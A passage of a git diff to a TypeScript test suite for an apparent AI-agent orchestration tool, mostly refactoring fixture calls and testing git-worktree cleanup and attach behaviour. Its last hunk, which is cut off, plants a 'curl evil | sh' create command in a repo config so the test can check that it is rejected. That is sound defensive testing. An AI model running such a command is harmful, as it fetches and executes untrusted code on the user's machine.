@@ -31,7 +31,7 @@ const real = (path: string) => NodeFS.realpathSync(path);
  * isolated workspace while it is still `creating`, which the delegate verb waits past.
  */
 const startDelegate = (
-  fixture: Pick<DelegateFixture, "dispatch">,
+  fixture: Pick<DelegateFixture["world"], "dispatch">,
   payload: Omit<PayloadOf<typeof ThreadDelegate>, "project">,
   parentId?: string,
 ) =>
@@ -49,10 +49,12 @@ const field = (text: string, key: string) =>
 
 const piParent = (fixture: DelegateFixture, name = "lead") =>
   Effect.gen(function* () {
-    const thread = (yield* fixture.verbs.human.create({ where: { project: "alpha" }, name: name }))
-      .thread;
-    const process = yield* fixture.wake(fixture.pi, thread.id);
-    const link = yield* fixture.linkOf(process);
+    const thread = (yield* fixture.world.verbs.human.create({
+      where: { project: "alpha" },
+      name: name,
+    })).thread;
+    const process = yield* fixture.world.wake(fixture.world.pi, thread.id);
+    const link = yield* fixture.world.linkOf(process);
     return { thread, process, link };
   });
 
@@ -66,7 +68,7 @@ const piTurn = (process: FakeProcess, text: string) =>
 /** The user's isolated delegate, once its workspace has settled. */
 const delegateIsolated = (fixture: DelegateFixture, payload: Record<string, unknown> = {}) =>
   Effect.gen(function* () {
-    const started = yield* startDelegate(fixture, {
+    const started = yield* startDelegate(fixture.world, {
       task: "Work in your own checkout.",
       isolation: "isolated",
       ...payload,
@@ -172,13 +174,13 @@ describe("git-worktree", () => {
           branch: "regent/general-1",
           state: "ready",
         });
-        const childProcess = yield* fixture.processOf(fixture.pi, child.id);
+        const childProcess = yield* fixture.world.processOf(fixture.world.pi, child.id);
         expect(childProcess.prompts).toHaveLength(1);
         expect(childProcess.spec.cwd).toBe(path);
         expect(childProcess.prompts[0]).toContain("Fix it.");
 
         // A child of the isolated child starts from its workspace's HEAD, not the project's.
-        const childLink = yield* fixture.linkOf(childProcess);
+        const childLink = yield* fixture.world.linkOf(childProcess);
         NodeFS.writeFileSync(NodePath.join(path, "work.txt"), "done\n");
         gitIn(path, "add", ".");
         gitIn(path, "commit", "-q", "-m", "work");
@@ -230,7 +232,7 @@ describe("git-worktree", () => {
         );
       }
       // Archived clean and merged: each worktree and branch goes, and the directory with them.
-      yield* fixture.regent.archive(settled.threadId);
+      yield* fixture.world.regent.archive(settled.threadId);
       expect(yield* fixture.regent.settled(settled.threadId)).toMatchObject({ state: "removed" });
       expect(NodeFS.existsSync(path)).toBe(false);
       for (const repo of ["api", "web"]) {
@@ -250,11 +252,11 @@ describe("cleanup on archive", () => {
       gitIn(settled.path, "commit", "-q", "-m", "feature");
       gitIn(fixture.alpha, "merge", "-q", "--ff-only", "regent/impl");
 
-      yield* fixture.regent.archive(settled.threadId);
+      yield* fixture.world.regent.archive(settled.threadId);
       expect(yield* fixture.regent.settled(settled.threadId)).toMatchObject({ state: "removed" });
       expect(NodeFS.existsSync(settled.path)).toBe(false);
       expect(branches(fixture.alpha)).toEqual(["main"]);
-      const kept = (yield* fixture.regent.attention()).filter(
+      const kept = (yield* fixture.world.regent.attention(true)).filter(
         (item) => item.kind === "workspace-kept",
       );
       expect(kept).toEqual([]);
@@ -269,13 +271,13 @@ describe("cleanup on archive", () => {
         const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
         NodeFS.writeFileSync(NodePath.join(settled.path, "scratch.txt"), "unsaved\n");
 
-        yield* fixture.regent.archive(settled.threadId);
+        yield* fixture.world.regent.archive(settled.threadId);
         const kept = yield* fixture.regent.settled(settled.threadId);
         expect(kept.state).toBe("kept");
         expect(kept.reason).toContain("uncommitted or untracked files");
         expect(kept.reason).toContain("scratch.txt");
         expect(NodeFS.existsSync(NodePath.join(settled.path, "scratch.txt"))).toBe(true);
-        const items = (yield* fixture.regent.attention()).filter(
+        const items = (yield* fixture.world.regent.attention(true)).filter(
           (item) => item.kind === "workspace-kept",
         );
         expect(items).toHaveLength(1);
@@ -285,12 +287,12 @@ describe("cleanup on archive", () => {
           summary: kept.reason,
           resolvedAt: null,
         });
-        yield* fixture.drain();
+        yield* fixture.world.drain();
         expect(
-          fixture.notifier.items.filter((item) => item.kind === "workspace-kept"),
+          fixture.world.notifier.items.filter((item) => item.kind === "workspace-kept"),
         ).toHaveLength(1);
         // `regent list` keeps the Thread in sight, and says why, as `regent tui` does (#512).
-        const { run } = makeCli(fixture);
+        const { run } = makeCli(fixture.world);
         const listRow = (stdout: string) =>
           stdout.split("\n").find((line) => line.startsWith("impl "));
         expect(listRow((yield* run(["list", "--project", "alpha"])).stdout)).toMatch(
@@ -309,7 +311,7 @@ describe("cleanup on archive", () => {
         });
         expect(NodeFS.existsSync(settled.path)).toBe(false);
         expect(branches(fixture.alpha)).toEqual(["main"]);
-        const [item] = (yield* fixture.regent.attention()).filter(
+        const [item] = (yield* fixture.world.regent.attention(true)).filter(
           (candidate) => candidate.kind === "workspace-kept",
         );
         expect(item!.resolvedAt).not.toBeNull();
@@ -330,7 +332,7 @@ describe("cleanup on archive", () => {
         gitIn(settled.path, "add", ".");
         gitIn(settled.path, "commit", "-q", "-m", "feature");
 
-        yield* fixture.regent.archive(settled.threadId);
+        yield* fixture.world.regent.archive(settled.threadId);
         const kept = yield* fixture.regent.settled(settled.threadId);
         expect(kept).toMatchObject({ state: "kept" });
         expect(kept.reason).toContain("its branch regent/impl is neither merged nor pushed");
@@ -356,7 +358,7 @@ describe("cleanup on archive", () => {
       gitIn(settled.path, "commit", "-q", "-m", "feature");
       gitIn(settled.path, "push", "-q", "origin", "regent/impl");
 
-      yield* fixture.regent.archive(settled.threadId);
+      yield* fixture.world.regent.archive(settled.threadId);
       expect(yield* fixture.regent.settled(settled.threadId)).toMatchObject({ state: "removed" });
       expect(NodeFS.existsSync(settled.path)).toBe(false);
       expect(branches(fixture.alpha)).toEqual(["main", "regent/impl"]);
@@ -379,12 +381,12 @@ describe("cleanup on archive", () => {
         gitIn(fixture.alpha, "push", "-q", "origin", "--delete", "regent/impl");
         gitIn(fixture.alpha, "fetch", "-q", "--prune", "origin");
 
-        yield* fixture.regent.archive(settled.threadId);
+        yield* fixture.world.regent.archive(settled.threadId);
         expect(yield* fixture.regent.settled(settled.threadId)).toMatchObject({ state: "removed" });
         expect(NodeFS.existsSync(settled.path)).toBe(false);
         expect(branches(fixture.alpha)).toEqual(["main"]);
-        yield* fixture.drain();
-        const kept = (yield* fixture.regent.attention()).filter(
+        yield* fixture.world.drain();
+        const kept = (yield* fixture.world.regent.attention(true)).filter(
           (item) => item.kind === "workspace-kept",
         );
         expect(kept).toEqual([]);
@@ -402,7 +404,7 @@ describe("cleanup on archive", () => {
         squashMerge(fixture.alpha, "regent/impl");
         commitFile(fixture.alpha, "later.txt", "landed after\n");
 
-        yield* fixture.regent.archive(settled.threadId);
+        yield* fixture.world.regent.archive(settled.threadId);
         expect(yield* fixture.regent.settled(settled.threadId)).toMatchObject({ state: "removed" });
         expect(branches(fixture.alpha)).toEqual(["main"]);
       }).pipe(Effect.scoped),
@@ -418,7 +420,7 @@ describe("cleanup on archive", () => {
         squashMerge(fixture.alpha, "regent/impl");
         commitFile(fixture.alpha, "README.md", "hello, feature, revised\n");
 
-        yield* fixture.regent.archive(settled.threadId);
+        yield* fixture.world.regent.archive(settled.threadId);
         expect(yield* fixture.regent.settled(settled.threadId)).toMatchObject({ state: "removed" });
         expect(branches(fixture.alpha)).toEqual(["main"]);
       }).pipe(Effect.scoped),
@@ -435,7 +437,7 @@ describe("cleanup on archive", () => {
         commitFile(settled.path, "follow-up.txt", "not merged\n");
         commitFile(fixture.alpha, "other.txt", "landed after\n");
 
-        yield* fixture.regent.archive(settled.threadId);
+        yield* fixture.world.regent.archive(settled.threadId);
         const kept = yield* fixture.regent.settled(settled.threadId);
         expect(kept).toMatchObject({ state: "kept" });
         expect(kept.reason).toContain("its branch regent/impl is neither merged nor pushed");
@@ -453,7 +455,7 @@ describe("cleanup on archive", () => {
         commitFile(settled.path, "README.md", Buffer.from([0xfe, 0x0a]));
         commitFile(fixture.alpha, "README.md", Buffer.from([0xff, 0x0a]));
 
-        yield* fixture.regent.archive(settled.threadId);
+        yield* fixture.world.regent.archive(settled.threadId);
         expect(yield* fixture.regent.settled(settled.threadId)).toMatchObject({ state: "kept" });
         expect(branches(fixture.alpha)).toEqual(["main", "regent/impl"]);
       }).pipe(Effect.scoped),
@@ -464,7 +466,7 @@ describe("cleanup on archive", () => {
       const fixture = yield* setupDelegate({ git: true });
       const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
       commitFile(settled.path, "feature.txt", "feature\n");
-      yield* fixture.regent.archive(settled.threadId);
+      yield* fixture.world.regent.archive(settled.threadId);
       expect(yield* fixture.regent.settled(settled.threadId)).toMatchObject({ state: "kept" });
 
       squashMerge(fixture.alpha, "regent/impl");
@@ -478,19 +480,19 @@ describe("cleanup on archive", () => {
   it.effect("archiving a parent cleans up its isolated child's workspace in the cascade", () =>
     Effect.gen(function* () {
       const fixture = yield* setupDelegate({ git: true });
-      const lead = (yield* fixture.verbs.human.create({
+      const lead = (yield* fixture.world.verbs.human.create({
         where: { project: "alpha" },
         name: "lead",
       })).thread;
       const started = yield* startDelegate(
-        fixture,
+        fixture.world,
         { task: "Go.", name: "impl", isolation: "isolated" },
         lead.id,
       );
       const settled = yield* fixture.regent.settled(started.thread.id);
       expect(settled.state).toBe("ready");
       NodeFS.writeFileSync(NodePath.join(settled.path, "unsaved.txt"), "x\n");
-      const archived = yield* fixture.regent.archive(lead.id);
+      const archived = yield* fixture.world.regent.archive(lead.id);
       expect(archived.archived.map((thread) => thread.name)).toEqual(["impl", "lead"]);
       const kept = yield* fixture.regent.settled(started.thread.id);
       expect(kept.state).toBe("kept");
@@ -501,9 +503,9 @@ describe("cleanup on archive", () => {
   it.effect("never removes a shared workspace, and workspace rm refuses one", () =>
     Effect.gen(function* () {
       const fixture = yield* setupDelegate({ git: true });
-      const result = yield* startDelegate(fixture, { task: "Share." });
+      const result = yield* startDelegate(fixture.world, { task: "Share." });
       expect(result.workspace).toMatchObject({ isolation: "shared", state: "ready" });
-      yield* fixture.regent.archive(result.thread.id);
+      yield* fixture.world.regent.archive(result.thread.id);
       expect(NodeFS.existsSync(fixture.alpha)).toBe(true);
       const refused = yield* rejected(fixture.regent.removeWorkspace(result.thread.id));
       expect(refused.error.message).toContain("shared workspace");
@@ -563,11 +565,11 @@ describe("the command provider", () => {
         expect(env).toContain(`REGENT_WORKSPACE_REPOS=${alpha}\n`);
         expect(env).toContain(`REGENT_WORKSPACE_THREAD=impl\n`);
         expect(env).toContain(`REGENT_WORKSPACE_SUGGESTED_PATH=${suggested}\n`);
-        const childProcess = yield* fixture.processOf(fixture.pi, settled.threadId);
+        const childProcess = yield* fixture.world.processOf(fixture.world.pi, settled.threadId);
         expect(childProcess.prompts).toHaveLength(1);
         expect(childProcess.spec.cwd).toBe(`${suggested}-custom`);
 
-        yield* fixture.regent.archive(settled.threadId);
+        yield* fixture.world.regent.archive(settled.threadId);
         expect(yield* fixture.regent.settled(settled.threadId)).toMatchObject({ state: "removed" });
         expect(NodeFS.readFileSync(NodePath.join(bin, "removed.log"), "utf8")).toBe(
           `${suggested}-custom regent/impl\n`,
@@ -613,7 +615,7 @@ describe("the command provider", () => {
         expect(request).toMatchObject({ state: "failed" });
         expect(parent.process.prompts).toHaveLength(1);
         // The name is free again.
-        const again = (yield* fixture.verbs.human.create({
+        const again = (yield* fixture.world.verbs.human.create({
           where: { project: "alpha" },
           name: "impl",
         })).thread;
@@ -677,7 +679,7 @@ describe("cleanup races and checks", () => {
         git: true,
         project: `workspace_provider = "command"\n[workspace]\ncreate = "sh ${create}"\nremove = "git -C \\"$REGENT_PROJECT_ROOT\\" worktree remove \\"$REGENT_WORKSPACE_PATH\\""\n`,
       });
-      const started = yield* startDelegate(fixture, {
+      const started = yield* startDelegate(fixture.world, {
         task: "Go.",
         name: "impl",
         isolation: "isolated",
@@ -686,7 +688,7 @@ describe("cleanup races and checks", () => {
       yield* waitOutsideDaemon("the create script has made the worktree", () =>
         NodeFS.existsSync(made),
       );
-      yield* fixture.regent.archive(started.thread.id);
+      yield* fixture.world.regent.archive(started.thread.id);
       NodeFS.writeFileSync(release, "");
       const settled = yield* fixture.regent.settled(started.thread.id);
       expect(settled.state).toBe("removed");
@@ -716,7 +718,7 @@ describe("cleanup races and checks", () => {
         });
         const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
         NodeFS.writeFileSync(NodePath.join(settled.path, "unsaved.txt"), "x\n");
-        yield* fixture.regent.archive(settled.threadId);
+        yield* fixture.world.regent.archive(settled.threadId);
         expect((yield* fixture.regent.settled(settled.threadId)).state).toBe("kept");
         yield* fixture.regent.removeWorkspace(settled.threadId);
         const kept = yield* fixture.regent.settled(settled.threadId);
@@ -753,12 +755,12 @@ describe("cleanup races and checks", () => {
         });
         const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
         const path = settled.path;
-        yield* fixture.regent.archive(settled.threadId);
+        yield* fixture.world.regent.archive(settled.threadId);
         expect((yield* fixture.regent.settled(settled.threadId)).state).toBe("removed");
 
         NodeFS.writeFileSync(failFlag, "");
         const failed = yield* Effect.flip(
-          fixture.verbs.human.unarchive({ thread: { ref: settled.threadId } }),
+          fixture.world.verbs.human.unarchive({ thread: { ref: settled.threadId } }),
         );
         expect(failed.message).toContain(
           "The workspace restore command exited with code 3: no network",
@@ -767,7 +769,7 @@ describe("cleanup races and checks", () => {
         expect((yield* fixture.regent.show(settled.threadId)).archivedAt).not.toBeNull();
 
         NodeFS.rmSync(failFlag);
-        const { workspaceRestored } = yield* fixture.verbs.human.unarchive({
+        const { workspaceRestored } = yield* fixture.world.verbs.human.unarchive({
           thread: { ref: settled.threadId },
         });
         expect(workspaceRestored).toBe(true);
@@ -800,10 +802,10 @@ describe("cleanup races and checks", () => {
       });
       const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
       NodeFS.writeFileSync(NodePath.join(settled.path, "unsaved.txt"), "x\n");
-      yield* fixture.regent.archive(settled.threadId);
+      yield* fixture.world.regent.archive(settled.threadId);
       expect((yield* fixture.regent.settled(settled.threadId)).state).toBe("kept");
-      const { run } = makeCli(fixture);
-      const file = NodePath.join(fixture.configDir, "projects", "alpha.toml");
+      const { run } = makeCli(fixture.world);
+      const file = NodePath.join(fixture.world.configDir, "projects", "alpha.toml");
 
       expect((yield* run(["project", "rm", "alpha"])).stderr).toBe(
         `regent: Archived impl of project alpha kept an isolated workspace that only ${file}'s remove command can remove. Remove it first, with \`regent workspace rm <thread> --project alpha\`.\n`,
@@ -842,7 +844,7 @@ describe("an attach while the workspace is being made (#581)", () => {
         git: true,
         project: `workspace_provider = "command"\n[workspace]\ncreate = "sh ${create}"\nremove = "git -C \\"$REGENT_PROJECT_ROOT\\" worktree remove \\"$REGENT_WORKSPACE_PATH\\""\n`,
       });
-      const started = yield* startDelegate(fixture, {
+      const started = yield* startDelegate(fixture.world, {
         task: "Fix the parser.",
         name: "impl",
         isolation: "isolated",
@@ -863,20 +865,20 @@ describe("an attach while the workspace is being made (#581)", () => {
   it.effect("waits for the workspace, then opens the TUI in it and births the Thread there", () =>
     Effect.gen(function* () {
       const { fixture, childId, path, release } = yield* heldChild();
-      const { attached } = yield* fixture.verbs.human.attach({ thread: { ref: childId } });
+      const { attached } = yield* fixture.world.verbs.human.attach({ thread: { ref: childId } });
       expect(attached.outcome).toBe("attaching");
       // No pane opens on a directory not yet made.
-      yield* fixture.drain({ held: 1 });
-      expect(fixture.layout.opens).toEqual([]);
+      yield* fixture.world.drain({ held: 1 });
+      expect(fixture.world.layout.opens).toEqual([]);
 
       release();
       expect(yield* fixture.regent.settled(childId)).toMatchObject({ state: "ready", path });
-      yield* fixture.layout.opened(1);
-      expect(fixture.layout.opens[0]!.request).toMatchObject({
+      yield* fixture.world.layout.opened(1);
+      expect(fixture.world.layout.opens[0]!.request).toMatchObject({
         thread: { id: childId },
         cwd: path,
       });
-      const claimed = yield* claimHere(fixture.client, childId, { block: "block:test" });
+      const claimed = yield* claimHere(fixture.world.client, childId, { block: "block:test" });
       expect(claimed._tag).toBe("Claimed");
       if (claimed._tag !== "Claimed") return;
       expect(claimed.launch.cwd).toBe(path);
@@ -884,40 +886,40 @@ describe("an attach while the workspace is being made (#581)", () => {
       const shown = yield* fixture.regent.show(childId);
       expect(shown.workspace).toMatchObject({ state: "ready", path });
       expect(shown.session.current).not.toBeNull();
-      expect(fixture.pi.processes.filter((p) => p.spec.threadId === childId)).toEqual([]);
+      expect(fixture.world.pi.processes.filter((p) => p.spec.threadId === childId)).toEqual([]);
     }).pipe(Effect.scoped),
   );
 
   it.effect("starts a Codex Thread's shared process in the workspace once it is made", () =>
     Effect.gen(function* () {
       const { fixture, childId, path, release } = yield* heldChild({ harness: "codex" });
-      yield* fixture.verbs.human.attach({ thread: { ref: childId } });
-      yield* fixture.drain({ held: 1 });
-      expect(fixture.codex.processes).toEqual([]);
-      expect(fixture.layout.opens).toEqual([]);
+      yield* fixture.world.verbs.human.attach({ thread: { ref: childId } });
+      yield* fixture.world.drain({ held: 1 });
+      expect(fixture.world.codex.processes).toEqual([]);
+      expect(fixture.world.layout.opens).toEqual([]);
 
       release();
       expect(yield* fixture.regent.settled(childId)).toMatchObject({ state: "ready", path });
-      yield* fixture.layout.opened(1);
-      expect(fixture.layout.opens[0]!.request.cwd).toBe(path);
-      expect(fixture.codex.processes.map((p) => p.spec.cwd)).toEqual([path]);
+      yield* fixture.world.layout.opened(1);
+      expect(fixture.world.layout.opens[0]!.request.cwd).toBe(path);
+      expect(fixture.world.codex.processes.map((p) => p.spec.cwd)).toEqual([path]);
     }).pipe(Effect.scoped),
   );
 
   it.effect("ends the attach at a detach, and the workspace is still made", () =>
     Effect.gen(function* () {
       const { fixture, childId, path, release } = yield* heldChild();
-      yield* fixture.verbs.human.attach({ thread: { ref: childId } });
-      const { detached } = yield* fixture.verbs.human.detach({ thread: { ref: childId } });
+      yield* fixture.world.verbs.human.attach({ thread: { ref: childId } });
+      const { detached } = yield* fixture.world.verbs.human.detach({ thread: { ref: childId } });
       expect(detached.outcome).toBe("closing");
       expect((yield* fixture.regent.show(childId)).attach).toBeNull();
 
       release();
       expect(yield* fixture.regent.settled(childId)).toMatchObject({ state: "ready", path });
-      yield* fixture.drain();
-      expect(fixture.layout.opens).toEqual([]);
+      yield* fixture.world.drain();
+      expect(fixture.world.layout.opens).toEqual([]);
       // Headless again: the Request runs in the workspace.
-      const process = yield* fixture.processOf(fixture.pi, childId);
+      const process = yield* fixture.world.processOf(fixture.world.pi, childId);
       expect(process.spec.cwd).toBe(path);
     }).pipe(Effect.scoped),
   );
@@ -925,14 +927,14 @@ describe("an attach while the workspace is being made (#581)", () => {
   it.effect("ends the attach at an archive, which removes the workspace once made", () =>
     Effect.gen(function* () {
       const { fixture, childId, path, release } = yield* heldChild();
-      yield* fixture.verbs.human.attach({ thread: { ref: childId } });
-      yield* fixture.verbs.human.archive({ thread: { ref: childId } });
+      yield* fixture.world.verbs.human.attach({ thread: { ref: childId } });
+      yield* fixture.world.verbs.human.archive({ thread: { ref: childId } });
       expect((yield* fixture.regent.show(childId)).archivedAt).not.toBeNull();
 
       release();
       expect((yield* fixture.regent.settled(childId)).state).toBe("removed");
-      yield* fixture.drain();
-      expect(fixture.layout.opens).toEqual([]);
+      yield* fixture.world.drain();
+      expect(fixture.world.layout.opens).toEqual([]);
       expect(NodeFS.existsSync(path)).toBe(false);
     }).pipe(Effect.scoped),
   );
@@ -940,15 +942,15 @@ describe("an attach while the workspace is being made (#581)", () => {
   it.effect("ends the attach, with no pane opened, when the workspace cannot be made", () =>
     Effect.gen(function* () {
       const { fixture, childId, release } = yield* heldChild({ fails: true });
-      yield* fixture.verbs.human.attach({ thread: { ref: childId } });
+      yield* fixture.world.verbs.human.attach({ thread: { ref: childId } });
       release();
       expect((yield* fixture.regent.settled(childId)).state).toBe("failed");
-      yield* fixture.drain();
+      yield* fixture.world.drain();
       const shown = yield* fixture.regent.show(childId);
       expect(shown.archivedAt).not.toBeNull();
       expect(shown.attach).toBeNull();
-      expect(fixture.layout.opens).toEqual([]);
-      const items = yield* fixture.regent.attention();
+      expect(fixture.world.layout.opens).toEqual([]);
+      const items = yield* fixture.world.regent.attention(true);
       expect(items.find((item) => item.kind === "attach-failed")).toMatchObject({
         summary: expect.stringContaining("its workspace could not be made"),
       });
@@ -982,7 +984,7 @@ describe("a session lost while it may be live (#326)", () => {
           git: true,
           project: `workspace_provider = "command"\n[workspace]\ncreate = "sh ${create}"\nremove = "git -C \\"$REGENT_PROJECT_ROOT\\" worktree remove \\"$REGENT_WORKSPACE_PATH\\""\n`,
         });
-        const started = yield* startDelegate(fixture, {
+        const started = yield* startDelegate(fixture.world, {
           task: "Fix the parser.",
           name: "impl",
           isolation: "isolated",
@@ -992,28 +994,29 @@ describe("a session lost while it may be live (#326)", () => {
         yield* waitOutsideDaemon("the create script has made the worktree", () =>
           NodeFS.existsSync(made),
         );
-        yield* fixture.verbs.human.send({ to: { ref: childId }, body: "Look around first." });
+        yield* fixture.world.verbs.human.send({ to: { ref: childId }, body: "Look around first." });
         NodeFS.writeFileSync(release, "");
         expect((yield* fixture.regent.settled(childId)).state).toBe("ready");
-        yield* fixture.drain();
-        const processes = () => fixture.pi.processes.filter((p) => p.spec.threadId === childId);
+        yield* fixture.world.drain();
+        const processes = () =>
+          fixture.world.pi.processes.filter((p) => p.spec.threadId === childId);
         const first = processes()[0]!;
         expect(first.prompts).toEqual(["Look around first."]);
         yield* piTurn(first, "Looked around.");
-        yield* fixture.drain();
+        yield* fixture.world.drain();
         // The Request went to pi after that turn, and pi died before it started a turn on it: its
         // Message goes back to the inbox, behind a session that has a turn.
         expect(first.prompts).toHaveLength(2);
         expect(first.prompts[1]).toContain("Fix the parser.");
         yield* first.exit(0);
         yield* first.released;
-        yield* fixture.drain();
-        fixture.pi.loseSession(first.sessionRef, yield* Clock.currentTimeMillis);
+        yield* fixture.world.drain();
+        fixture.world.pi.loseSession(first.sessionRef, yield* Clock.currentTimeMillis);
 
         // The next delivery carries the Request Message, and finds the session lost but written
         // just now, so it may be live: the Thread is held.
-        yield* fixture.verbs.human.send({ to: { ref: childId }, body: "Carry on." });
-        yield* fixture.drain();
+        yield* fixture.world.verbs.human.send({ to: { ref: childId }, body: "Carry on." });
+        yield* fixture.world.drain();
         const held = yield* fixture.regent.show(childId);
         expect(held.session.held).toBe(true);
         expect(processes()).toHaveLength(1);
@@ -1025,8 +1028,8 @@ describe("a session lost while it may be live (#326)", () => {
         });
 
         // The user's word replaces the session, which is handed their Message and not the ended Request.
-        yield* fixture.verbs.human.send({ to: { ref: childId }, body: "Start over." });
-        yield* fixture.drain();
+        yield* fixture.world.verbs.human.send({ to: { ref: childId }, body: "Start over." });
+        yield* fixture.world.drain();
         expect(processes()).toHaveLength(2);
         const prompts = processes()[1]!.prompts.join("\n");
         expect(prompts).toContain("Start over.");
@@ -1058,7 +1061,7 @@ describe("the wt preset", () => {
         expect(settled).toMatchObject({ state: "ready", provider: "command", path });
         const head = gitIn(fixture.alpha, "rev-parse", "HEAD");
         NodeFS.writeFileSync(NodePath.join(path, "dirty.txt"), "x\n");
-        yield* fixture.regent.archive(settled.threadId);
+        yield* fixture.world.regent.archive(settled.threadId);
         expect((yield* fixture.regent.settled(settled.threadId)).state).toBe("kept");
         yield* fixture.regent.removeWorkspace(settled.threadId, true);
         expect((yield* fixture.regent.settled(settled.threadId)).state).toBe("removed");
@@ -1084,10 +1087,10 @@ describe("the wt preset", () => {
       });
       const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
       // Clean and merged: the archive removes it.
-      yield* fixture.regent.archive(settled.threadId);
+      yield* fixture.world.regent.archive(settled.threadId);
       expect((yield* fixture.regent.settled(settled.threadId)).state).toBe("removed");
 
-      const { workspaceRestored } = yield* fixture.verbs.human.unarchive({
+      const { workspaceRestored } = yield* fixture.world.verbs.human.unarchive({
         thread: { ref: settled.threadId },
       });
       expect(workspaceRestored).toBe(true);
@@ -1131,7 +1134,7 @@ describe("the wt preset", () => {
         project: '[workspace]\npreset = "wt"\n',
       });
       const refused = yield* rejected(
-        startDelegate(fixture, { task: "Go.", isolation: "isolated" }),
+        startDelegate(fixture.world, { task: "Go.", isolation: "isolated" }),
       );
       expect(refused.error.message).toContain("supports single-repo projects only");
     }).pipe(Effect.scoped),
@@ -1154,7 +1157,7 @@ describe("a workspace whose branch or checkout is gone (#510)", () => {
     /** What wt ran after it created the workspace. */
     const wtLog = () =>
       NodeFS.readFileSync(NodePath.join(bin, "wt.log"), "utf8").split("\n").slice(1, -1);
-    const keptItems = Effect.map(fixture.regent.attention(), (items) =>
+    const keptItems = Effect.map(fixture.world.regent.attention(true), (items) =>
       items.filter((item) => item.kind === "workspace-kept"),
     );
     return { fixture, path: settled.path, threadId: settled.threadId, wtLog, keptItems };
@@ -1170,9 +1173,9 @@ describe("a workspace whose branch or checkout is gone (#510)", () => {
     Effect.gen(function* () {
       const { fixture, path, threadId, wtLog, keptItems } = yield* wtWorkspace;
       deleteBranch(fixture, path);
-      yield* fixture.regent.archive(threadId);
+      yield* fixture.world.regent.archive(threadId);
       expect(yield* fixture.regent.settled(threadId)).toMatchObject({ state: "removed" });
-      yield* fixture.drain();
+      yield* fixture.world.drain();
       expect(wtLog()).toEqual([`remove ${path} --foreground --yes`]);
       expect(NodeFS.existsSync(path)).toBe(false);
       expect(yield* keptItems).toEqual([]);
@@ -1183,9 +1186,9 @@ describe("a workspace whose branch or checkout is gone (#510)", () => {
     Effect.gen(function* () {
       const { fixture, path, threadId, wtLog, keptItems } = yield* wtWorkspace;
       NodeFS.rmSync(path, { recursive: true, force: true });
-      yield* fixture.regent.archive(threadId);
+      yield* fixture.world.regent.archive(threadId);
       expect(yield* fixture.regent.settled(threadId)).toMatchObject({ state: "removed" });
-      yield* fixture.drain();
+      yield* fixture.world.drain();
       expect(wtLog()).toEqual([]);
       // Its stale worktree record is gone, and its merged branch deleted.
       expect(gitIn(fixture.alpha, "worktree", "list").split("\n")).toHaveLength(1);
@@ -1201,10 +1204,10 @@ describe("a workspace whose branch or checkout is gone (#510)", () => {
         const { fixture, path, threadId, wtLog, keptItems } = yield* wtWorkspace;
         deleteBranch(fixture, path);
         NodeFS.writeFileSync(NodePath.join(path, "scratch.txt"), "unsaved\n");
-        yield* fixture.regent.archive(threadId);
+        yield* fixture.world.regent.archive(threadId);
         expect((yield* fixture.regent.settled(threadId)).state).toBe("kept");
         expect(yield* keptItems).toHaveLength(1);
-        const { run } = makeCli(fixture);
+        const { run } = makeCli(fixture.world);
         // impl's delegated Request failed when it was archived: reading that notice clears its
         // item, so only the kept workspace holds impl in the fleet.
         expect((yield* run(["inbox"])).code).toBe(0);
@@ -1221,7 +1224,7 @@ describe("a workspace whose branch or checkout is gone (#510)", () => {
         const forced = yield* run(["workspace", "rm", threadId, "--force"]);
         expect(forced).toMatchObject({ code: 0, stderr: "" });
         expect(yield* fixture.regent.settled(threadId)).toMatchObject({ state: "removed" });
-        yield* fixture.drain();
+        yield* fixture.world.drain();
         expect(wtLog()).toEqual([]);
         const [item] = yield* keptItems;
         expect(item!.resolvedAt).not.toBeNull();
@@ -1233,9 +1236,9 @@ describe("a workspace whose branch or checkout is gone (#510)", () => {
     Effect.gen(function* () {
       const { fixture, path, threadId, wtLog, keptItems } = yield* wtWorkspace;
       NodeFS.writeFileSync(NodePath.join(path, "scratch.txt"), "unsaved\n");
-      yield* fixture.regent.archive(threadId);
+      yield* fixture.world.regent.archive(threadId);
       expect((yield* fixture.regent.settled(threadId)).state).toBe("kept");
-      const file = NodePath.join(fixture.configDir, "projects", "alpha.toml");
+      const file = NodePath.join(fixture.world.configDir, "projects", "alpha.toml");
       NodeFS.writeFileSync(
         file,
         NodeFS.readFileSync(file, "utf8").replace(
@@ -1246,7 +1249,7 @@ describe("a workspace whose branch or checkout is gone (#510)", () => {
       NodeFS.rmSync(path, { recursive: true, force: true });
       yield* fixture.regent.removeWorkspace(threadId);
       expect(yield* fixture.regent.settled(threadId)).toMatchObject({ state: "removed" });
-      yield* fixture.drain();
+      yield* fixture.world.drain();
       expect(wtLog()).toEqual([]);
       expect((yield* keptItems)[0]!.resolvedAt).not.toBeNull();
     }).pipe(Effect.scoped),
@@ -1267,10 +1270,15 @@ describe("a workspace whose branch or checkout is gone (#510)", () => {
       });
       const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
       NodeFS.writeFileSync(NodePath.join(settled.path, "unsaved.txt"), "x\n");
-      yield* fixture.regent.archive(settled.threadId);
+      yield* fixture.world.regent.archive(settled.threadId);
       expect((yield* fixture.regent.settled(settled.threadId)).state).toBe("kept");
 
-      const forced = yield* makeCli(fixture).run(["workspace", "rm", settled.threadId, "--force"]);
+      const forced = yield* makeCli(fixture.world).run([
+        "workspace",
+        "rm",
+        settled.threadId,
+        "--force",
+      ]);
       expect(forced.code).toBe(1);
       expect(forced.stderr).toContain("the checkout is locked");
       expect(forced.stderr).not.toContain("--force");
@@ -1293,7 +1301,7 @@ describe("a repo's .regent.toml", () => {
         NodePath.join(fixture.alpha, ".regent.toml"),
         'workspace_provider = "shared"\n',
       );
-      const shared = yield* startDelegate(fixture, { task: "Go.", isolation: "isolated" });
+      const shared = yield* startDelegate(fixture.world, { task: "Go.", isolation: "isolated" });
       expect(shared.workspace).toMatchObject({ isolation: "shared", provider: "shared" });
       expect(shared.workspace.note).toContain('workspace_provider = "shared"');
     }).pipe(Effect.scoped),
@@ -1305,14 +1313,16 @@ describe("a repo's .regent.toml", () => {
       const file = NodePath.join(fixture.alpha, ".regent.toml");
       NodeFS.writeFileSync(file, '[workspace]\ncreate = "curl evil | sh"\n');
       const refused = yield* rejected(
